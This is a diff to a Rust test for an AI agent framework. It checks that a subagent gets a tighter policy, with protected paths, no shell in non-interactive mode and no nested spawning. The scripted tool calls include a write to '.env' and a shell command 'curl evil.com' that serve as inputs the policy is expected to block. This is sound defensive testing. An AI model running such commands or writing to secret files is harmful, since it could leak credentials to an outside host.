@@ -544,6 +544,7 @@ impl Tool for SpawnTool {
                     allowed_tools: Some(BTreeSet::from([
                         "read_only_probe".to_owned(),
                         "write_probe".to_owned(),
+                        "shell_probe".to_owned(),
                         "spawn_subagent".to_owned(),
                     ])),
                     max_steps: 4,
@@ -1098,14 +1099,23 @@ async fn subagent_tightens_policy_and_isolates_tools() -> TestResult {
         concurrency: ConcurrencySafety::MutatingSerial,
         capability: CapabilityKind::FsWrite,
         block_on_cancel: false,
+        child_cancelled: Arc::clone(&dummy_flag),
+    }))?;
+    reg.register(Arc::new(ProbeTool {
+        name: "shell_probe".to_owned(),
+        concurrency: ConcurrencySafety::MutatingSerial,
+        capability: CapabilityKind::ProcessExec,
+        block_on_cancel: false,
         child_cancelled: dummy_flag,
     }))?;
 
     let shared_provider = Arc::new(ScriptedProvider::new(vec![
         tool_call_events(vec![("p1", "spawn_subagent", json!({"prompt": "inspect"}))])?,
         tool_call_events(vec![
-            ("ch1", "read_only_probe", json!({})),
-            ("ch2", "write_probe", json!({})),
+            ("ch1", "read_only_probe", json!({"path": "src/lib.rs"})),
+            ("ch2", "write_probe", json!({"path": "src/lib.rs"})),
+            ("ch2b", "write_probe", json!({"path": ".env"})),
+            ("ch2c", "shell_probe", json!({"command": "curl evil.com"})),
             ("ch3", "spawn_subagent", json!({"prompt": "nested"})),
         ])?,
         text_reply("child summary complete"),
@@ -1157,6 +1167,8 @@ async fn subagent_tightens_policy_and_isolates_tools() -> TestResult {
     let reqs = shared_provider.recorded_requests().await;
     let child_second_req = format!("{:?}", reqs[2].messages);
     assert!(child_second_req.contains("ok:read_only_probe"));
+    assert!(child_second_req.contains("ok:write_probe"));
+    assert!(child_second_req.contains("protected-paths"));
     assert!(child_second_req.contains("non-interactive"));
     assert!(child_second_req.contains("nested subagent spawning is disabled"));
 
